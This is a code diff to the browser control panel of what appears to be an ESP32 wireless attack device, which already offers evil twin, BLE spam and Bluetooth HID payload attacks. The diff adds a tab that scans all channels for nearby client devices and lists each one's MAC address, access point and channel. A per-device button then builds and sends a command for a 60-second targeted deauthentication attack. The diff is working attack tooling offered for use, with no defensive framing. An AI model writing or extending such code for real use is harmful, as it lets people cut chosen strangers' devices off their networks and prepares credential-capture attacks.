@@ -9,7 +9,8 @@ var AttackTypeEnum  = {
     ATTACK_TYPE_EVIL_TWIN:   6,
     ATTACK_TYPE_BT_SPAM:     7,
     ATTACK_TYPE_CLONE:       8,
-    ATTACK_TYPE_BT_PAYLOAD:  9
+    ATTACK_TYPE_BT_PAYLOAD:  9,
+    ATTACK_TYPE_STATION_DEAUTH: 10
 };
 
 var selectedApElements    = [];
@@ -514,7 +515,7 @@ function runAttack() {
      *   Byte 4   — ap count       OR  beacon mode   (beacon spam, repurposed)
      *   Byte 5+  — AP index list  (unused for beacon spam)
      */
-    var buf = new ArrayBuffer(5 + MAX_TARGETS);
+    var buf = new ArrayBuffer(5 + MAX_TARGETS + 14);
     var arr = new Uint8Array(buf);
 
     arr[0] = attackType;
@@ -525,6 +526,7 @@ function runAttack() {
     ? beaconMode
     : ids.length;
     ids.forEach(function (id, i) { arr[5 + i] = id; });
+    arr[5 + MAX_TARGETS] = 0;   /* station_set: 0 = normal AP attack */
 
     currentAttackType = attackType;
 
@@ -1124,6 +1126,7 @@ function attackTypeName(t) {
         case AttackTypeEnum.ATTACK_TYPE_BT_SPAM:     return "BLE Spam";
         case AttackTypeEnum.ATTACK_TYPE_CLONE:       return "Super Clone";
         case AttackTypeEnum.ATTACK_TYPE_BT_PAYLOAD:  return "BT Payload (HID)";
+        case AttackTypeEnum.ATTACK_TYPE_STATION_DEAUTH: return "Deauth — one device";
         default: return "Unknown (" + t + ")";
     }
 }
@@ -1191,4 +1194,113 @@ function startBackgroundFx() {
         }
         requestAnimationFrame(frame);
     })();
+}
+
+/* ── Devices tab ─────────────────────────────────── */
+var stationList = [];
+
+function macToBytes(str, arr, offset) {
+    var parts = String(str || "").split(":");
+    for (var i = 0; i < 6; i++) {
+        arr[offset + i] = (parts.length === 6) ? (parseInt(parts[i], 16) & 0xFF) : 0;
+    }
+}
+
+function stationError(msg) {
+    var tbody = document.getElementById("station-list");
+    if (tbody) tbody.innerHTML = '<tr><td colspan="5" class="table-empty-msg err">' + msg + '</td></tr>';
+}
+
+function refreshStations() {
+    var tbody = document.getElementById("station-list");
+    if (tbody) tbody.innerHTML = '<tr><td colspan="5" class="table-empty-msg">Sweeping every channel…</td></tr>';
+
+    fetch('http://192.168.4.1/scan?stations=1', { method: 'POST' })
+        .then(function () { pollStations(0); })
+        .catch(function () { stationError('Could not reach the ESP32.'); });
+}
+
+function pollStations(attempt) {
+    if (attempt > 80) { stationError('The sweep did not finish. Try again.'); return; }
+    fetch('http://192.168.4.1/scan-status')
+        .then(function (r) { return r.json(); })
+        .then(function (s) {
+            if (s && s.scanning) {
+                setTimeout(function () { pollStations(attempt + 1); }, 250);
+            } else {
+                loadStations();
+            }
+        })
+        .catch(function () { stationError('Could not reach the ESP32.'); });
+}
+
+function loadStations() {
+    fetch('http://192.168.4.1/stations')
+        .then(function (r) { return r.json(); })
+        .then(function (d) {
+            stationList = (d && d.stations) ? d.stations : [];
+            renderStations();
+        })
+        .catch(function () { stationError('Could not read the device list.'); });
+}
+
+function renderStations() {
+    var tbody = document.getElementById("station-list");
+    var badge = document.getElementById("station-count-badge");
+    if (badge) badge.textContent = stationList.length + " found";
+    if (!tbody) return;
+
+    if (stationList.length === 0) {
+        tbody.innerHTML = '<tr><td colspan="5" class="table-empty-msg">No client devices heard. Phones that are asleep do not transmit.</td></tr>';
+        return;
+    }
+
+    tbody.innerHTML = "";
+    stationList.forEach(function (st, i) {
+        var rssi = st.rssi;
+        var cls = rssi >= -60 ? "sig-strong" : rssi >= -75 ? "sig-ok" : "sig-weak";
+        var ap = (st.bssid && st.bssid !== "00:00:00:00:00:00") ? st.bssid : "—";
+        var tr = document.createElement("tr");
+        tr.innerHTML =
+            '<td class="td-ssid"><code>' + escapeHtml(st.mac) + '</code></td>' +
+            '<td class="td-bssid"><code>' + escapeHtml(ap) + '</code></td>' +
+            '<td class="td-rssi"><span class="' + cls + '">' + rssi + ' dBm</span></td>' +
+            '<td>' + (st.channel || "—") + '</td>' +
+            '<td><button class="btn-secondary" onclick="deauthStation(' + i + ')">Deauth</button></td>';
+        tbody.appendChild(tr);
+    });
+}
+
+function deauthStation(i) {
+    var st = stationList[i];
+    if (!st) return;
+    if (!st.bssid || st.bssid === "00:00:00:00:00:00") {
+        showDialog("No access point was seen for this device yet. Run Find Devices again while it is connected.");
+        return;
+    }
+
+    var buf = new ArrayBuffer(5 + 16 + 14);
+    var arr = new Uint8Array(buf);
+    arr[0] = AttackTypeEnum.ATTACK_TYPE_STATION_DEAUTH;
+    arr[1] = 0;
+    arr[2] = 60; arr[3] = 0;          /* 60 s, then it stops on its own */
+    arr[4] = 0;
+    arr[21] = 1;                      /* station_set */
+    macToBytes(st.mac, arr, 22);
+    macToBytes(st.bssid, arr, 28);
+    arr[34] = st.channel || 0;
+
+    currentAttackType = AttackTypeEnum.ATTACK_TYPE_STATION_DEAUTH;
+    switchTab("attack");
+    setRunningVisible(true);
+    setResultVisible(false);
+    var infoEl = document.getElementById("running-attack-info");
+    if (infoEl) infoEl.textContent = attackTypeName(AttackTypeEnum.ATTACK_TYPE_STATION_DEAUTH);
+    startLinkWatchdog();
+
+    var xhr = new XMLHttpRequest();
+    xhr.open("POST", "http://192.168.4.1/run-attack", true);
+    xhr.onload = function () { hideLinkLost(); setTimeout(getStatus, 500); };
+    xhr.onerror = function () { showLinkLost(); };
+    xhr.send(buf);
 }
